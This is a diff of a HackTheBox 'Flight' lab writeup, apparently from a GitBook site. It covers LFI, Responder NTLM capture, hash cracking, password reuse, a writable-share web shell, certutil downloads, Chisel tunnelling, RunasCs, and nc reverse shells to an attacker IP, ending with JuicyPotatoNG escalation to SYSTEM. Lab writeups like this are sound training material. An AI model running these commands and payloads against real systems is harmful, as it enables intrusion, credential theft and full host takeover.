@@ -1,33 +1,39 @@
 ---
-hidden: true
+description: >-
+  Flight HackTheBox Windows hard writeup covering LFI, NTLMv2 capture, SMB share
+  abuse, and initial access.
 icon: microsoft
 ---
 
-# Flight
+# Flight HackTheBox Writeup: LFI, NTLM Capture and SMB Web Shell
 
 {% embed url="https://app.hackthebox.com/machines/Flight" %}
+
+This writeup documents the path to initial access on Flight.
 
 {% hint style="warning" %}
 **Skills:**
 
-*
+* Virtual-host discovery and Windows local file inclusion
+* NTLMv2 capture, offline cracking, and credential reuse
+* Writable SMB shares and PHP web-shell deployment
 {% endhint %}
 
-## Reconnaissance&#x20;
+## Reconnaissance
 
-espacio de trabajo creacion
+Create a dedicated workspace and verify connectivity to the target.
 
 {% code overflow="wrap" %}
 ```bash
 mkdir {nmap,content,script,exploit}
 
-ping -c 1 10.129.228.128
+ping -c 1 10.129.228.120
 ```
 {% endcode %}
 
 <figure><img src="../../.gitbook/assets/image (2522).png" alt=""><figcaption></figcaption></figure>
 
-scan nmap&#x20;
+Run a full TCP scan to identify exposed services.
 
 {% code overflow="wrap" %}
 ```bash
@@ -39,7 +45,7 @@ nmap -p- --open -sS -n -Pn --min-rate 5000 -vvv 10.129.228.120 -oG allPorts
 
 <figure><img src="../../.gitbook/assets/image (2526).png" alt=""><figcaption></figcaption></figure>
 
-scan version nmap&#x20;
+Run service and version detection against the discovered ports.
 
 {% code overflow="wrap" %}
 ```bash
@@ -49,7 +55,7 @@ nmap -sCV -Pn -p53,80,88,135,139,389,445,464,593,636,3268,3269,5985,9389,49667,4
 
 <figure><img src="../../.gitbook/assets/image (2661).png" alt=""><figcaption></figcaption></figure>
 
-vemos que el dominio es flight.htb
+The SMB service identifies the Active Directory domain as `flight.htb`.
 
 {% code overflow="wrap" %}
 ```bash
@@ -57,7 +63,7 @@ nxc smb 10.129.228.120
 ```
 {% endcode %}
 
-lo añadimos al etc hosts
+Add the domain to `/etc/hosts`.
 
 {% code overflow="wrap" %}
 ```bash
@@ -67,11 +73,11 @@ echo '10.129.228.120 flight.htb' >> /etc/hosts
 
 <figure><img src="../../.gitbook/assets/image (2548).png" alt=""><figcaption></figcaption></figure>
 
-vemos que en flight.htb no parece haber nada interesante&#x20;
+The primary virtual host does not expose an immediate attack surface.
 
 <figure><img src="../../.gitbook/assets/image (2558).png" alt=""><figcaption></figcaption></figure>
 
-vamos a hacer brute force de subdomains y nos encunetra school
+Enumerate virtual hosts to find additional web applications. This reveals `school.flight.htb`.
 
 {% code overflow="wrap" %}
 ```bash
@@ -81,7 +87,7 @@ gobuster vhost -u "flight.htb" -w `fzf-wordlists` --append-domain -t 50
 
 <figure><img src="../../.gitbook/assets/image (2550).png" alt=""><figcaption></figcaption></figure>
 
-lo añadimos tambien&#x20;
+Add the discovered virtual host to `/etc/hosts`.
 
 {% code overflow="wrap" %}
 ```bash
@@ -89,11 +95,11 @@ echo '10.129.228.120 school.flight.htb flight.htb' >> /etc/hosts
 ```
 {% endcode %}
 
-y vemos que la pagina hay esto&#x20;
+The new virtual host exposes a school website.
 
 <figure><img src="../../.gitbook/assets/image (2567).png" alt=""><figcaption></figcaption></figure>
 
-y vemos que hay un parametro view que apunta la pagina que queremos ver
+The `view` parameter selects the page to load.
 
 {% code overflow="wrap" %}
 ```bash
@@ -103,7 +109,7 @@ index.php?view=about.html
 
 <figure><img src="../../.gitbook/assets/image (2614).png" alt=""><figcaption></figcaption></figure>
 
-y vemos que poninedo el full path podemos leer cualquier arcgivo del sistema
+Supplying an absolute Windows path confirms a local file inclusion vulnerability.
 
 ```bash
 index.php?view=c:/WINDOWS/system32/drivers/etc/hosts
@@ -111,7 +117,7 @@ index.php?view=c:/WINDOWS/system32/drivers/etc/hosts
 
 <figure><img src="../../.gitbook/assets/image (2620).png" alt=""><figcaption></figcaption></figure>
 
-vemos que podemos ver los logs de apache tambien
+The same vulnerability can read Apache log files.
 
 {% code overflow="wrap" %}
 ```bash
@@ -121,7 +127,7 @@ view=C:/xampp/apache/logs/error.log
 
 <figure><img src="../../.gitbook/assets/image (2621).png" alt=""><figcaption></figcaption></figure>
 
-vamos a enviar un curl&#x20;
+Attempt log poisoning by sending PHP code in the `User-Agent` header.
 
 {% code overflow="wrap" %}
 ```bash
@@ -131,7 +137,7 @@ curl -A '<?php system($_GET["cmd"]); ?>' "http://school.flight.htb/thispagedoesn
 
 <figure><img src="../../.gitbook/assets/image (2623).png" alt=""><figcaption></figcaption></figure>
 
-pero no funciona
+The payload reaches the log, but inclusion does not execute the PHP code.
 
 {% code overflow="wrap" %}
 ```bash
@@ -141,7 +147,7 @@ index.php?view=C:/xampp/apache/logs/access.log&cmd=whoami
 
 <figure><img src="../../.gitbook/assets/image (2628).png" alt=""><figcaption></figcaption></figure>
 
-vamos a ponernos en escucha con el responder y vamos a apuntar an uestro servidor y poner una ruta que no existe&#x20;
+Force an SMB authentication attempt by loading a nonexistent UNC path. Start Responder first.
 
 {% code overflow="wrap" %}
 ```bash
@@ -149,7 +155,7 @@ responder -I tun0
 ```
 {% endcode %}
 
-y apuntamos a una ruta que no existe
+Request a nonexistent resource from the attacking host.
 
 {% code overflow="wrap" %}
 ```bash
@@ -157,11 +163,11 @@ index.php?view=//10.10.15.2/iwdijdidwijdw
 ```
 {% endcode %}
 
-y capturamos el hash
+Responder captures an NTLMv2 hash.
 
 <figure><img src="../../.gitbook/assets/image (2631).png" alt=""><figcaption></figcaption></figure>
 
-y vamos a creackearlo
+Crack the captured hash with John the Ripper.
 
 {% code overflow="wrap" %}
 ```bash
@@ -174,7 +180,7 @@ john --wordlist=`fzf-wordlists` hash
 
 <figure><img src="../../.gitbook/assets/image (2632).png" alt=""><figcaption></figcaption></figure>
 
-perfecto vamos a enumerar usuarios
+Use the recovered `svc_apache` credentials to enumerate domain users.
 
 {% code overflow="wrap" %}
 ```bash
@@ -200,7 +206,7 @@ rpcclient -U 'svc_apache%S@Ss!K@*t13' 10.129.228.120 -c 'enumdomusers'  | grep -
 
 <figure><img src="../../.gitbook/assets/image (2634).png" alt=""><figcaption></figcaption></figure>
 
-vamos a enum con smamp y hay todas estas carptetas
+Enumerate the SMB shares available to `svc_apache`.
 
 {% code overflow="wrap" %}
 ```bash
@@ -214,7 +220,7 @@ smbmap -H 10.129.228.120 -u 'svc_apache' -p 'S@Ss!K@*t13'
 
 <figure><img src="../../.gitbook/assets/image (2637).png" alt=""><figcaption></figcaption></figure>
 
-y nos descargamos todo
+Download the available share contents for offline review.
 
 {% code overflow="wrap" %}
 ```bash
@@ -228,23 +234,23 @@ smbclient --user "svc_apache" --password 'S@Ss!K@*t13' "//10.129.228.120/Shared"
 
 <figure><img src="../../.gitbook/assets/image (2653).png" alt=""><figcaption></figcaption></figure>
 
-pero no hay nada...
+The downloaded files do not contain useful data.
 
-y de momentocon el usuario svc\_apache no tenemos mucho derecho
+The `svc_apache` account has limited access.
 
-vamos a ver si alguno de los usuarios actualies usa esa misma contraseña
+Test the recovered password against the enumerated users.
 
 {% code overflow="wrap" %}
 ```bash
-nxc smb 10.129.228.120 -u users.txt -p 'S@Ss!K@*t13' --continue-on-succes
+nxc smb 10.129.228.120 -u users.txt -p 'S@Ss!K@*t13' --continue-on-success
 ```
 {% endcode %}
 
-y vemos que el usuario S.Moon tambien la usa
+The password is reused by the `S.Moon` account.
 
 <figure><img src="../../.gitbook/assets/image (2660).png" alt=""><figcaption></figcaption></figure>
 
-una cosa ocurre con este usuario muy rara y es que con smb map me pone read only
+`smbmap` reports read-only access for this account.
 
 {% code overflow="wrap" %}
 ```bash
@@ -252,7 +258,7 @@ smbmap -H flight.htb -u s.moon -p 'S@Ss!K@*t13'
 ```
 {% endcode %}
 
-y con nxc me pone read and wirte en el folder share&#x20;
+However, NetExec reports write access to the `Shared` folder.
 
 {% code overflow="wrap" %}
 ```bash
@@ -262,13 +268,13 @@ nxc smb 10.129.228.120 -u s.moon -p 'S@Ss!K@*t13' --shares
 
 <figure><img src="../../.gitbook/assets/image (2703).png" alt=""><figcaption></figcaption></figure>
 
-### Infecting the SMB share with malicious files
+### Capturing credentials through a writable SMB share
 
-vamos a usar el tool&#x20;
+Use `ntlm_theft` to generate files that trigger NTLM authentication when opened.
 
 {% embed url="https://github.com/Greenwolf/ntlm_theft" %}
 
-vamos a generar los ficheris que apunten a mi responder&#x20;
+Generate files that point to the Responder listener.
 
 {% code overflow="wrap" %}
 ```bash
@@ -278,7 +284,7 @@ python3 ntlm_theft.py -g all -s 10.10.15.2 -f test
 
 <figure><img src="../../.gitbook/assets/image (2711).png" alt=""><figcaption></figcaption></figure>
 
-nos conectmoas por smb
+Connect to the writable `Shared` share as `S.Moon`.
 
 {% code overflow="wrap" %}
 ```bash
@@ -286,7 +292,7 @@ smbclient --user 's.moon' --password 'S@Ss!K@*t13' "//10.129.228.120/Shared"
 ```
 {% endcode %}
 
-nos ponemos en escucha con el responder
+Start Responder and wait for a victim to open an uploaded file.
 
 {% code overflow="wrap" %}
 ```bash
@@ -294,7 +300,7 @@ responder -I tun0
 ```
 {% endcode %}
 
-nos vamos a conectar y vamos a uplaod ficheros de la caprta test&#x20;
+Upload the generated files from the `test` directory.
 
 {% code overflow="wrap" %}
 ```bash
@@ -307,11 +313,11 @@ y
 ```
 {% endcode %}
 
-y algunos nos lo deja y otros no&#x20;
+Some generated files upload successfully, while others are blocked.
 
 <figure><img src="../../.gitbook/assets/image (2714).png" alt=""><figcaption></figcaption></figure>
 
-y recibimos un hash del usuario  c,bum
+Responder receives an NTLMv2 hash for `c.bum`.
 
 {% code overflow="wrap" %}
 ```
@@ -319,7 +325,7 @@ c.bum::flight.htb:1122334455667788:6AF00B5057024CB0853C8ED5842BBC31:010100000000
 ```
 {% endcode %}
 
-y crackeamos el hash
+Crack the captured hash.
 
 {% code overflow="wrap" %}
 ```bash
@@ -327,7 +333,7 @@ john --wordlist=`fzf-wordlists` hash2
 ```
 {% endcode %}
 
-la password es : Tikkycoll\_431012284
+The recovered password is `Tikkycoll_431012284`.
 
 {% code overflow="wrap" %}
 ```bash
@@ -335,7 +341,7 @@ nxc smb 10.129.228.120 -u c.bum -p 'Tikkycoll_431012284'
 ```
 {% endcode %}
 
-y vemos que podemos escirbir en web
+The `c.bum` account has write access to the `Web` share.
 
 {% code overflow="wrap" %}
 ```bash
@@ -345,7 +351,7 @@ smbmap -H flight.htb -u c.bum -p 'Tikkycoll_431012284'
 
 <figure><img src="../../.gitbook/assets/image (2725).png" alt=""><figcaption></figcaption></figure>
 
-vamos a subir un cmd..php
+Create a simple PHP web shell.
 
 {% code overflow="wrap" %}
 ```bash
@@ -353,11 +359,11 @@ vamos a subir un cmd..php
 ```
 {% endcode %}
 
-nos conectamos y lo subimos
+Connect to the share and upload the web shell.
 
 {% code overflow="wrap" %}
 ```bash
-smbclient --user 'c.bum' --password 'Tikkycoll_431012284' "//10.129.228.120/web
+smbclient --user 'c.bum' --password 'Tikkycoll_431012284' "//10.129.228.120/web"
 cd flight.htb
 put cmd.php
 ```
@@ -365,7 +371,7 @@ put cmd.php
 
 <figure><img src="../../.gitbook/assets/image (2760).png" alt=""><figcaption></figcaption></figure>
 
-y luego vamos a y tenemos rce
+The uploaded file provides remote command execution.
 
 {% code overflow="wrap" %}
 ```bash
@@ -375,7 +381,13 @@ http://flight.htb/cmd.php?cmd=whoami
 
 <figure><img src="../../.gitbook/assets/image (2769).png" alt=""><figcaption></figcaption></figure>
 
-vamos a subir una revershelll
+### Initial access
+
+Upload a PHP reverse shell to obtain an interactive session.
+
+{% hint style="warning" %}
+The source below retains its original callback settings. Update the address and port before uploading it.
+{% endhint %}
 
 {% code overflow="wrap" %}
 ```bash
@@ -565,7 +577,7 @@ echo '</pre>';
 ```
 {% endcode %}
 
-nos ponemos en escuha puerto4444&#x20;
+Start a listener on port `4444`.
 
 {% code overflow="wrap" %}
 ```bash
@@ -573,7 +585,195 @@ rlwrap -nvlp 4444
 ```
 {% endcode %}
 
-y conseugnmos acceso
+The reverse shell provides initial access to the target.
 
 <figure><img src="../../.gitbook/assets/image (2770).png" alt=""><figcaption></figcaption></figure>
 
+Enumerate listening TCP ports from the compromised host.
+
+{% code overflow="wrap" %}
+```bash
+netstat -ano -p tcp | findstr "0.0.0.0"
+```
+{% endcode %}
+
+The host exposes an internal service on port `8000`.
+
+<figure><img src="../../.gitbook/assets/image.png" alt=""><figcaption></figcaption></figure>
+
+Download Chisel on the attacking host.
+
+{% code overflow="wrap" %}
+```bash
+wget https://github.com/jpillora/chisel/releases/download/v1.12.0/chisel_1.12.0_windows_amd64.zip
+
+unzip chisel_1.12.0_windows_amd64.zip
+```
+{% endcode %}
+
+<figure><img src="../../.gitbook/assets/image (1).png" alt=""><figcaption></figcaption></figure>
+
+Transfer Chisel to the compromised host.
+
+{% code overflow="wrap" %}
+```bash
+certutil -urlcache -split -f "http://10.10.15.2:1234/chisel.exe" "C:\Temp\chisel.exe"
+```
+{% endcode %}
+
+Create a reverse tunnel to access port `8000`.
+
+Start the Chisel server on the attacking host.
+
+{% code overflow="wrap" %}
+```bash
+chisel server -p 8888 -reverse
+```
+{% endcode %}
+
+Start the Chisel client on the compromised host.
+
+{% code overflow="wrap" %}
+```bash
+.\chisel.exe client 10.10.15.2:8888 R:8081:127.0.0.1:8000
+```
+{% endcode %}
+
+Browse to `http://127.0.0.1:8081/` to access the forwarded service.
+
+<figure><img src="../../.gitbook/assets/image (2).png" alt=""><figcaption></figcaption></figure>
+
+The exposed application enables the next lateral movement step.
+
+### Lateral Movement to c.bum with RunasCs <a href="#id-2080" id="id-2080"></a>
+
+A shell as `svc_apache` is useful but we need c.bum's context. Windows doesn't have `su` — but **RunasCs** can spawn a new process as a different user and redirect output to a listener:
+
+{% code overflow="wrap" %}
+```bash
+wget https://raw.githubusercontent.com/antonioCoco/RunasCs/refs/heads/master/Invoke-RunasCs.ps1
+
+cp /opt/lists/seclists/Web-Shells/FuzzDB/nc.exe .
+python3 -m http.server 8000
+```
+{% endcode %}
+
+<figure><img src="../../.gitbook/assets/image (3).png" alt=""><figcaption></figcaption></figure>
+
+{% code overflow="wrap" %}
+```powershell
+certutil -urlcache -split -f "http://10.10.15.2:8000/Invoke-RunasCs.ps1" "C:\Temp\Invoke-RunasCs.ps1"
+certutil -urlcache -split -f "http://10.10.15.2:8000/nc.exe" "C:\Temp\nc.exe"
+Import-Module ./Invoke-RunasCs.ps1
+```
+{% endcode %}
+
+Use RunasCs to start a reverse shell as `c.bum`.
+
+Start a listener on port `3344`.
+
+{% code overflow="wrap" %}
+```bash
+rlwrap nc -nvlp 3344
+```
+{% endcode %}
+
+{% code overflow="wrap" %}
+```bash
+Invoke-RunasCs -Username c.bum -Password 'Tikkycoll_431012284' -Command powershell.exe -Remote 10.10.15.2:3344
+```
+{% endcode %}
+
+<figure><img src="../../.gitbook/assets/image (4).png" alt=""><figcaption></figcaption></figure>
+
+The new session runs as `c.bum` and retrieves the user flag.
+
+<figure><img src="../../.gitbook/assets/image (5).png" alt=""><figcaption></figcaption></figure>
+
+{% code overflow="wrap" %}
+```bash
+certutil -urlcache -split -f "http://10.10.15.2:8000/cmd.aspx" "C:\Inetpub\development\cmd.aspx"
+```
+{% endcode %}
+
+Upload an ASPX payload to the `development` directory. It runs as `DefaultAppPool`.
+
+{% code overflow="wrap" %}
+```bash
+/c whoami
+```
+{% endcode %}
+
+<figure><img src="../../.gitbook/assets/image (6).png" alt=""><figcaption></figcaption></figure>
+
+The `DefaultAppPool` identity has `SeImpersonatePrivilege`.
+
+{% code overflow="wrap" %}
+```bash
+/c whoami /all
+```
+{% endcode %}
+
+<figure><img src="../../.gitbook/assets/image (7).png" alt=""><figcaption></figcaption></figure>
+
+Start a listener for the next reverse shell.
+
+{% code overflow="wrap" %}
+```bash
+rlwrap nc -nvlp 7777
+```
+{% endcode %}
+
+Execute the following command through the ASPX shell to obtain a reverse shell as `DefaultAppPool`.
+
+{% code overflow="wrap" %}
+```bash
+/c C:\temp\nc.exe -e cmd 10.10.15.2 7777
+```
+{% endcode %}
+
+The listener receives the reverse shell.
+
+<figure><img src="../../.gitbook/assets/image (2771).png" alt=""><figcaption></figcaption></figure>
+
+### Privilege Escalation
+
+Transfer JuicyPotatoNG to the `Temp` directory.
+
+{% embed url="https://github.com/antonioCoco/JuicyPotatoNG/releases/tag/v1.1" %}
+
+{% code overflow="wrap" %}
+```bash
+certutil -urlcache -split -f "http://10.10.15.2:8000/JuicyPotatoNG.exe" "C:\Temp\JuicyPotatoNG.exe"
+```
+{% endcode %}
+
+Start a listener on port `443`.
+
+{% code overflow="wrap" %}
+```bash
+rlwrap nc -nvlp 443
+```
+{% endcode %}
+
+Run JuicyPotatoNG from the `DefaultAppPool` shell. The initial command explicitly requests COM port `1337`.
+
+{% code overflow="wrap" %}
+```bash
+.\JuicyPotatoNG.exe -t * -p C:\Windows\System32\cmd.exe -a "/c C:\temp\nc.exe 10.10.15.2 443 -e cmd.exe" -l 1337
+```
+{% endcode %}
+
+JuicyPotatoNG requests a different COM port.
+
+<figure><img src="../../.gitbook/assets/image (2777).png" alt=""><figcaption></figcaption></figure>
+
+Remove the `-l 1337` option and run the command again. JuicyPotatoNG selects a compatible port and returns a SYSTEM shell.
+
+<figure><img src="../../.gitbook/assets/image (2784).png" alt=""><figcaption></figcaption></figure>
+
+### Root Flag
+
+The final shell runs as `NT AUTHORITY\SYSTEM` and provides the root flag.
+
+<figure><img src="../../.gitbook/assets/image (2785).png" alt=""><figcaption></figcaption></figure>
